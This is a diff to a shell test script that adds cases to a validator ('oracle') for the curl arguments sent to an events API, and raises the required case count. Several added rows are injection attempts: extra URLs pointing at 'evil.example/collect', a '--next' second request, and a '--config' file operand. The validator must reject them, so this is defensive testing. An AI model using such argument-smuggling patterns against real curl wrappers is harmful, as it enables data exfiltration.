@@ -428,8 +428,20 @@ printf '%s\0' --disable -G -X PUT --data-urlencode dataset=errors --config - 'ht
 oracle_expect_reject "the pair oracle rejects an explicit method override beside -G" "$argv_mut"
 printf '%s\0' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' 'https://example.invalid/not-events' > "$argv_mut"
 oracle_expect_reject "the pair oracle rejects a second non-events request URL" "$argv_mut"
-if (( oracle_rows < 16 )); then
-  printf 'FATAL: only %d curl-argv oracle rows ran, floor is 16\n' "$oracle_rows" >&2
+printf '%s\0' --disable -G -m 20 -g --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_accept "the pair oracle accepts the modelled short timeout and globoff flags" "$argv_mut"
+printf '%s\0' --disable -G --no-progress-meter 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects an unrecognized boolean spelling instead of swallowing its next URL" "$argv_mut"
+printf '%s\0' --disable -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' --next 'https://evil.example/collect' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a curl operation separator and second request" "$argv_mut"
+printf '%s\0' --disable -G --path-as-is 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a valid but unmodelled boolean spelling" "$argv_mut"
+printf '%s\0' --disable -G --data-urlencode dataset=errors --config /tmp/evil-curl-config 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a file curl config operand" "$argv_mut"
+printf '%s\0' --disable -G --data-urlencode dataset=errors --config - --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects duplicate curl config operands" "$argv_mut"
+if (( oracle_rows < 22 )); then
+  printf 'FATAL: only %d curl-argv oracle rows ran, floor is 22\n' "$oracle_rows" >&2
   exit 1
 fi
 
